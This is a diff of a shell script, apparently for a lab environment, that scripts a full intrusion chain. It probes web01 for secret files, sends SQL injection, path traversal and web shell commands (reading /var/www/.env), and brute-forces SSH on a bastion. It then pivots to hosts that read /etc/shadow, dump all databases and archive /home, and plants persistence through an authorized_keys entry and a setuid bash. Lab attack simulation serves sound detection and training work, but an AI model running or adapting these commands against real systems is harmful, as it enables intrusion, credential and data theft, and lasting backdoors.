@@ -1,23 +1,29 @@
 #!/bin/sh
-# The whole story, in order: scan, exploit, break in, pivot, steal data. Randomised like the others.
-STEP_TOTAL=4; . /lab/attacks/lib.sh
+# The whole intrusion, end to end, across the lab network: recon -> exploit web01 -> steal creds ->
+# break in to the bastion -> pivot -> domain + database + file server -> persistence.
+STEP_TOTAL=6; . /lab/attacks/lib.sh
 use_ip
-step "Scanning web01 for hidden files"
-for p in $(pick "$(rand 12 18)" .env .git/config admin/ backup.zip config.old db.sql phpmyadmin/ server-status .htpasswd \
-          old/ test/ admin.bak dump.sql .DS_Store web.config.bak .svn/entries console/ id_rsa secret.txt staging/); do
-    code=$(get "/$p"); sleep 0.$(rand 1 5)
+step "Reconnaissance against web01"
+for p in $(pick 14 .env .git/config admin/ login.php backup.zip config.old db.sql phpmyadmin/ \
+          server-status .htpasswd old/ test/ dump.sql api/v1/users id_rsa staging/); do
+    get "/$p" >/dev/null; sleep 0.$(rand 1 4)
 done
-say "scanned"
-step "Exploiting web01: SQL injection, path traversal, web shell"
+say "recon done"
+step "Exploiting web01 (SQL injection, path traversal, web shell)"
 hit "/products.php?id=1%27%20OR%20%271%27=%271"
 hit "/index.php?page=../../../../etc/passwd"
 shell=$(pick 1 uploads/cmd.php uploads/up.php)
-for c in $(pick 2 whoami id cat+/etc/hosts uname+-a); do hit "/$shell?cmd=$c"; nap; done
-step "Password guessing against bastion (SSH)"
+for c in whoami "cat+/var/www/.env"; do hit "/$shell?cmd=$c"; nap; done
+step "Brute forcing and breaking in to the bastion"
 guess bastion deploy root admin
-break_in bastion true
-step "Pivot to db01, read password hashes, dump the database"
-ssh_try bastion "$CREDS_USER" "$CREDS_PASS" \
-  "sshpass -p '$CREDS_PASS' ssh $SSHOPT $CREDS_USER@db01 'sudo cat /etc/shadow > /dev/null; sudo /usr/local/bin/mysqldump --all-databases > /tmp/all.sql; echo dumped on \$(hostname)'" \
-  && say "db01: /etc/shadow read, database dumped"
+break_in bastion "id"
+step "Pivoting across the corporate network"
+hop app01 "hostname; id"
+hop dc01 "sudo /usr/bin/cat /etc/shadow > /dev/null"
+step "Stealing the database and the file share"
+hop db01 "sudo /usr/local/bin/mysqldump --all-databases > /tmp/all.sql; echo dumped"
+hop files01 "tar czf /tmp/share.tgz /home 2>/dev/null; echo collected"
+step "Planting persistence on the bastion"
+break_in bastion "sudo /bin/sh -c 'echo attacker-key >> /root/.ssh/authorized_keys'; sudo /bin/chmod u+s /bin/bash"
+say "full attack chain complete across web01 -> bastion -> app01/dc01/db01/files01"
 done_attack "attack finished"
